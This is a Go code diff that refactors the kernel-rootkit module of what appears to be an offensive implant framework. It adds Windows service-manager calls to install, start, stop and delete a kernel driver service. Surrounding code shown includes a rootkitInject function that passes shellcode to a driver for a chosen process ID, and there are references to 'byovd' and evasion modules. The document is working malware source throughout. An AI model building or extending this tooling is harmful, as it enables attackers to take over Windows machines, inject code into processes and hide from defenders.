@@ -24,14 +24,24 @@ import (
 	"os"
 	"strings"
 	"syscall"
+	"time"
 	"unsafe"
 )
 
 var (
-	rkKernel32        = syscall.NewLazyDLL("kernel32.dll")
-	rkCreateFileW     = rkKernel32.NewProc("CreateFileW")
-	rkDeviceIoControl = rkKernel32.NewProc("DeviceIoControl")
-	rkCloseHandle     = rkKernel32.NewProc("CloseHandle")
+	rkKernel32             = syscall.NewLazyDLL("kernel32.dll")
+	rkCreateFileW          = rkKernel32.NewProc("CreateFileW")
+	rkDeviceIoControl      = rkKernel32.NewProc("DeviceIoControl")
+	rkCloseHandle          = rkKernel32.NewProc("CloseHandle")
+	rkAdvapi32             = syscall.NewLazyDLL("advapi32.dll")
+	rkOpenSCManagerW       = rkAdvapi32.NewProc("OpenSCManagerW")
+	rkCreateServiceW       = rkAdvapi32.NewProc("CreateServiceW")
+	rkOpenServiceW         = rkAdvapi32.NewProc("OpenServiceW")
+	rkStartServiceW        = rkAdvapi32.NewProc("StartServiceW")
+	rkControlService       = rkAdvapi32.NewProc("ControlService")
+	rkDeleteService        = rkAdvapi32.NewProc("DeleteService")
+	rkQueryServiceStatusEx = rkAdvapi32.NewProc("QueryServiceStatusEx")
+	rkCloseServiceHandle   = rkAdvapi32.NewProc("CloseServiceHandle")
 )
 
 const (
@@ -48,7 +58,34 @@ const (
 	rkKindProcess  = 5
 
 	rkInvalidHandle = ^uintptr(0)
+
+	rkSCManagerConnect       = 0x0001
+	rkSCManagerCreateService = 0x0002
+	rkServiceAllAccess       = 0xF01FF
+	rkServiceKernelDriver    = 1
+	rkServiceDemandStart     = 3
+	rkServiceErrorIgnore     = 0
+	rkServiceControlStop     = 0x00000001
+	rkServiceStopped         = 0x00000001
+	rkServiceStartPending    = 0x00000002
+	rkServiceStopPending     = 0x00000003
+	rkServiceRunning         = 0x00000004
+	rkServiceContinuePend    = 0x00000005
+	rkServicePausePending    = 0x00000006
+	rkServicePaused          = 0x00000007
 )
+
+type rkServiceStatusProcess struct {
+	ServiceType             uint32
+	CurrentState            uint32
+	ControlsAccepted        uint32
+	Win32ExitCode           uint32
+	ServiceSpecificExitCode uint32
+	CheckPoint              uint32
+	WaitHint                uint32
+	ProcessID               uint32
+	ServiceFlags            uint32
+}
 
 type rkStatusResponse struct {
 	Version          uint32
@@ -169,7 +206,7 @@ func rootkitUnload(service string) (string, error) {
 		}
 		rkClose(h)
 	}
-	out, uerr := driverUnloadWindows(service)
+	out, uerr := rkStopAndDeleteService(service)
 	if uerr != nil {
 		return "", fmt.Errorf("rootkit_unload: %v (%s)", uerr, cleared)
 	}
@@ -293,28 +330,108 @@ func rootkitInject(pid uint32, shellcode []byte) (string, error) {
 	return fmt.Sprintf("rootkit_inject: driver accepted %d shellcode byte(s) for pid %d", len(shellcode), pid), nil
 }
 
+// rkServiceStateName formats a Win32 SERVICE_STATUS_PROCESS state code without
+// coupling kernel_rootkit to the optional sysadmin module.
+func rkServiceStateName(state uint32) string {
+	switch state {
+	case rkServiceStopped:
+		return "stopped"
+	case rkServiceStartPending:
+		return "start_pending"
+	case rkServiceStopPending:
+		return "stop_pending"
+	case rkServiceRunning:
+		return "running"
+	case rkServiceContinuePend:
+		return "continue_pending"
+	case rkServicePausePending:
+		return "pause_pending"
+	case rkServicePaused:
+		return "paused"
+	}
+	return fmt.Sprintf("state_%d", state)
+}
+
+// rkStopAndDeleteService stops (when running) and deletes one kernel driver
+// service via the SCM without coupling kernel_rootkit to the evasion module.
+func rkStopAndDeleteService(name string) (string, error) {
+	machine, _ := syscall.UTF16PtrFromString("")
+	db, _ := syscall.UTF16PtrFromString("ServicesActive")
+	scm, _, scmErr := rkOpenSCManagerW.Call(
+		uintptr(unsafe.Pointer(machine)), uintptr(unsafe.Pointer(db)), uintptr(rkSCManagerConnect),
+	)
+	if scm == 0 {
+		return "", fmt.Errorf("OpenSCManager failed: %v (elevation required)", scmErr)
+	}
+	defer rkCloseServiceHandle.Call(scm)
+
+	namePtr, err := syscall.UTF16PtrFromString(name)
+	if err != nil {
+		return "", fmt.Errorf("invalid service name")
+	}
+	svc, _, svcErr := rkOpenServiceW.Call(scm, uintptr(unsafe.Pointer(namePtr)), uintptr(rkServiceAllAccess))
+	if svc == 0 {
+		if errno, ok := svcErr.(syscall.Errno); ok && errno == 1060 {
+			return "", fmt.Errorf("service %q does not exist", name)
+		}
+		return "", fmt.Errorf("OpenService(%s): %v", name, svcErr)
+	}
+	defer rkCloseServiceHandle.Call(svc)
+
+	var st rkServiceStatusProcess
+	var needed uint32
+	qr, _, _ := rkQueryServiceStatusEx.Call(svc, 0, uintptr(unsafe.Pointer(&st)), unsafe.Sizeof(st), uintptr(unsafe.Pointer(&needed)))
+	wasRunning := qr != 0 && st.CurrentState != rkServiceStopped && st.CurrentState != rkServiceStopPending
+	if wasRunning {
+		var ctl rkServiceStatusProcess
+		r, _, ctlErr := rkControlService.Call(svc, rkServiceControlStop, uintptr(unsafe.Pointer(&ctl)))
+		if r == 0 {
+			if errno, ok := ctlErr.(syscall.Errno); !ok || errno != 1062 { // 1062 = not active
+				return "", fmt.Errorf("ControlService(%s, STOP) failed: %v", name, ctlErr)
+			}
+		}
+		for i := 0; i < 50; i++ {
+			var probe rkServiceStatusProcess
+			var n uint32
+			ok, _, _ := rkQueryServiceStatusEx.Call(svc, 0, uintptr(unsafe.Pointer(&probe)), unsafe.Sizeof(probe), uintptr(unsafe.Pointer(&n)))
+			if ok == 0 || probe.CurrentState == rkServiceStopped {
+				break
+			}
+			time.Sleep(100 * time.Millisecond)
+		}
+	}
+	dr, _, delErr := rkDeleteService.Call(svc)
+	if dr == 0 {
+		if errno, ok := delErr.(syscall.Errno); ok && errno == 1072 { // marked for delete
+			return fmt.Sprintf("service %q already marked for delete", name), nil
+		}
+		return "", fmt.Errorf("DeleteService(%s) failed: %v", name, delErr)
+	}
+	return fmt.Sprintf("service %q stopped=%t and deleted", name, wasRunning), nil
+}
+
 // rkServiceState returns a human-readable SCM state for one service name.
 func rkServiceState(name string) (string, error) {
 	machine, _ := syscall.UTF16PtrFromString("")
 	db, _ := syscall.UTF16PtrFromString("ServicesActive")
-	scm, _, scmErr := dcOpenSCManagerW.Call(uintptr(unsafe.Pointer(machine)), uintptr(unsafe.Pointer(db)), uintptr(dcSCManagerConnect))
+	scm, _, scmErr := rkOpenSCManagerW.Call(uintptr(unsafe.Pointer(machine)), uintptr(unsafe.Pointer(db)), uintptr(rkSCManagerConnect))
 	if scm == 0 {
 		return "", fmt.Errorf("OpenSCManager: %v", scmErr)
 	}
-	defer dcCloseServiceHandle.Call(scm)
+	defer rkCloseServiceHandle.Call(scm)
 	namePtr, _ := syscall.UTF16PtrFromString(name)
-	svc, _, svcErr := dcOpenServiceW.Call(scm, uintptr(unsafe.Pointer(namePtr)), uintptr(dcServiceAllAccess))
+	svc, _, svcErr := rkOpenServiceW.Call(scm, uintptr(unsafe.Pointer(namePtr)), uintptr(rkServiceAllAccess))
 	if svc == 0 {
 		return "", fmt.Errorf("service %q: %v", name, svcErr)
 	}
-	defer dcCloseServiceHandle.Call(svc)
-	var st serviceStatusProcess
+	defer rkCloseServiceHandle.Call(svc)
+	var st rkServiceStatusProcess
 	var needed uint32
-	ok, _, qerr := dcQueryServiceStatusEx.Call(svc, 0, uintptr(unsafe.Pointer(&st)), unsafe.Sizeof(st), uintptr(unsafe.Pointer(&needed)))
+	ok, _, qerr := rkQueryServiceStatusEx.Call(svc, 0, uintptr(unsafe.Pointer(&st)), unsafe.Sizeof(st), uintptr(unsafe.Pointer(&needed)))
 	if ok == 0 {
 		return "", fmt.Errorf("QueryServiceStatusEx: %v", qerr)
 	}
-	return serviceStateName(st.CurrentState), nil
+	return rkServiceStateName(st.CurrentState), nil
 }
 
 func serviceNameOr(name string) string {
@@ -330,39 +447,39 @@ func serviceNameOr(name string) string {
 func rkInstallAndStart(driverPath, service string) (bool, error) {
 	machine, _ := syscall.UTF16PtrFromString("")
 	db, _ := syscall.UTF16PtrFromString("ServicesActive")
-	scm, _, scmErr := dcOpenSCManagerW.Call(uintptr(unsafe.Pointer(machine)), uintptr(unsafe.Pointer(db)), uintptr(0x0002))
+	scm, _, scmErr := rkOpenSCManagerW.Call(uintptr(unsafe.Pointer(machine)), uintptr(unsafe.Pointer(db)), uintptr(rkSCManagerCreateService))
 	if scm == 0 {
 		return false, fmt.Errorf("OpenSCManager failed: %v (elevation required)", scmErr)
 	}
-	defer dcCloseServiceHandle.Call(scm)
+	defer rkCloseServiceHandle.Call(scm)
 	namePtr, _ := syscall.UTF16PtrFromString(service)
 	dispPtr, _ := syscall.UTF16PtrFromString(service)
 	binPtr, _ := syscall.UTF16PtrFromString(`\??\` + driverPath)
-	svc, _, _ := byovdCreateServiceW.Call(
+	svc, _, _ := rkCreateServiceW.Call(
 		scm,
 		uintptr(unsafe.Pointer(namePtr)),
 		uintptr(unsafe.Pointer(dispPtr)),
-		uintptr(0xF01FF), // SERVICE_ALL_ACCESS
-		uintptr(byovdServiceKernelDriver),
-		uintptr(byovdServiceDemandStart),
-		uintptr(byovdServiceErrorIgnore),
+		uintptr(rkServiceAllAccess),
+		uintptr(rkServiceKernelDriver),
+		uintptr(rkServiceDemandStart),
+		uintptr(rkServiceErrorIgnore),
 		uintptr(unsafe.Pointer(binPtr)),
 		0, 0, 0, 0, 0,
 	)
 	if svc == 0 {
-		svc, _, _ = byovdOpenServiceW.Call(scm, uintptr(unsafe.Pointer(namePtr)), uintptr(0xF01FF))
+		svc, _, _ = rkOpenServiceW.Call(scm, uintptr(unsafe.Pointer(namePtr)), uintptr(rkServiceAllAccess))
 		if svc == 0 {
 			return false, fmt.Errorf("CreateService/OpenService(%s) failed", service)
 		}
 	}
-	defer dcCloseServiceHandle.Call(svc)
-	ret, _, startErr := byovdStartServiceW.Call(svc, 0, 0)
+	defer rkCloseServiceHandle.Call(svc)
+	ret, _, startErr := rkStartServiceW.Call(svc, 0, 0)
 	if ret == 0 {
-		if errno, ok := lastSyscallError(); ok && errno == 1056 { // already running
+		if errno, ok := startErr.(syscall.Errno); ok && errno == 1056 { // already running
 			return true, nil
 		}
 		// Remove the service created for this call so a retry works.
-		byovdDeleteService.Call(svc)
+		rkDeleteService.Call(svc)
 		return false, fmt.Errorf("StartService(%s) failed: %v (driver must be signed for this host)", service, startErr)
 	}
 	return true, nil
